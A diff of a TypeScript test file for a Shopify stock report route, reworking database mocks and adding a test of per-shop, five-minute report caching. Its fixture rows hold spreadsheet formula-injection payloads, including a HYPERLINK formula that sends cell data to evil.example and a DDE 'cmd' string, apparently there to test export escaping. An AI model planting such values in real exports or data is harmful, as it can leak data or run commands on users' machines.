@@ -30,59 +30,53 @@ const PRODUCT = "gid://shopify/Product/1";
 const ITEM = "gid://shopify/InventoryItem/1";
 const LOCATION = "gid://shopify/Location/1";
 
+const CATALOG_ROW = {
+  variantGid: VARIANT,
+  productGid: PRODUCT,
+  productTitle: '=HYPERLINK("http://evil.example/?x="&A1,"Click")',
+  variantTitle: "+cmd|' /C calc'!A0",
+  displayName: null,
+  sku: "-2+3",
+  barcode: null,
+  vendor: "Northwind, Inc.",
+  productType: null,
+  productStatus: "ACTIVE",
+  priceAmount: new Decimal("19.99"),
+  priceCurrencyCode: "USD",
+  shopifyCreatedAt: new Date("2025-01-01T00:00:00Z"),
+  shopifyUpdatedAt: null,
+  inventoryItemGid: ITEM,
+  tracked: true,
+  unitCost: new Decimal("7.5"),
+  unitCostCurrencyCode: "USD",
+  unitCostAccess: "PRESENT",
+};
+
+const LEVEL_ROW = {
+  id: "l1",
+  inventoryItemGid: ITEM,
+  locationGid: LOCATION,
+  available: 3,
+  onHand: 4,
+  committed: 1,
+  incoming: 0,
+};
+
+const queryRaw = vi.fn(async (strings: TemplateStringsArray) => {
+  const sql = strings.join("?");
+  if (sql.includes('FROM "ShopifyVariantFact"')) return [CATALOG_ROW];
+  if (sql.includes('FROM "ShopifyInventoryLevelFact"')) return [LEVEL_ROW];
+  throw new Error(`Unexpected statement: ${sql}`);
+});
+
 const db = {
-  shopifyVariantFact: {
-    findMany: vi.fn(async () => [
-      {
-        id: "v1",
-        shopifyGid: VARIANT,
-        shopifyProductGid: PRODUCT,
-        title: "+cmd|' /C calc'!A0",
-        displayName: null,
-        sku: "-2+3",
-        barcode: null,
-        priceAmount: new Decimal("19.99"),
-        currencyCode: "USD",
-        shopifyCreatedAt: new Date("2025-01-01T00:00:00Z"),
-      },
-    ]),
-  },
-  shopifyProductFact: {
-    findMany: vi.fn(async () => [
-      {
-        shopifyGid: PRODUCT,
-        title: '=HYPERLINK("http://evil.example/?x="&A1,"Click")',
-        vendor: "Northwind, Inc.",
-        productType: null,
-        status: "ACTIVE",
-      },
-    ]),
-  },
-  shopifyInventoryItemFact: {
-    findMany: vi.fn(async () => [
-      {
-        shopifyGid: ITEM,
-        shopifyVariantGid: VARIANT,
-        tracked: true,
-        unitCostAmount: new Decimal("7.5"),
-        unitCostCurrencyCode: "USD",
-        unitCostAccess: "PRESENT",
-      },
-    ]),
-  },
+  authority: { shopId: "shop-a" },
+  $transaction: async (run: (tx: unknown) => Promise<unknown>) =>
+    run({ $queryRaw: queryRaw }),
   shopifyInventoryLevelFact: {
-    findMany: vi.fn(async () => [
-      {
-        id: "l1",
-        inventoryItemGid: ITEM,
-        locationGid: LOCATION,
-        availableQuantity: 3,
-        onHandQuantity: 4,
-        committedQuantity: 1,
-        incomingQuantity: 0,
-        shopifyUpdatedAt: new Date("2026-11-09T15:00:00Z"),
-      },
-    ]),
+    aggregate: vi.fn(async () => ({
+      _max: { shopifyUpdatedAt: new Date("2026-11-09T15:00:00Z") },
+    })),
   },
   shopifyLocationFact: {
     findMany: vi.fn(async () => [
@@ -260,6 +254,45 @@ describe("report page route", () => {
     ]);
     // Loader data crosses to the browser: no Decimal or function may be in it.
     expect(JSON.parse(JSON.stringify(data))).toEqual(data);
+  });
+
+  it("reuses a slow report's figures for the next page, and says so", async () => {
+    // Every look at the clock is two seconds later, so any report is slow.
+    let clock = 0;
+    const now = vi
+      .spyOn(performance, "now")
+      .mockImplementation(() => (clock += 2_000));
+    const open = async (query: string, shopId: string) => {
+      loadReportContext.mockResolvedValue({
+        ...context,
+        db: { ...db, authority: { shopId } },
+      });
+      const data = await pageLoader(
+        args(`/app/reports/stock-on-hand${query}`, "stock-on-hand"),
+      );
+      if (!data.ready) throw new Error("Expected a ready report");
+      return data.page;
+    };
+    queryRaw.mockClear();
+
+    const first = await open("", "slow-shop");
+    expect(first.freshness).toBe(
+      "Includes Shopify changes up to Nov 9, 2026, 10:00 AM EST.",
+    );
+    const reads = queryRaw.mock.calls.length;
+    const sorted = await open("?sort=onHand&dir=desc", "slow-shop");
+    expect(queryRaw).toHaveBeenCalledTimes(reads);
+    expect(sorted.table.rows).toEqual(first.table.rows);
+    expect(sorted.freshness).toMatch(
+      /up to Nov 9, 2026, 10:00 AM EST\. These figures were worked out at .+ and are kept for 5 minutes/,
+    );
+
+    // Another option is another report, and another shop reads its own stock.
+    await open("?stock=all", "slow-shop");
+    expect(queryRaw).toHaveBeenCalledTimes(reads * 2);
+    await open("", "other-shop");
+    expect(queryRaw).toHaveBeenCalledTimes(reads * 3);
+    now.mockRestore();
   });
 
   it("passes route params to the tenant check", async () => {
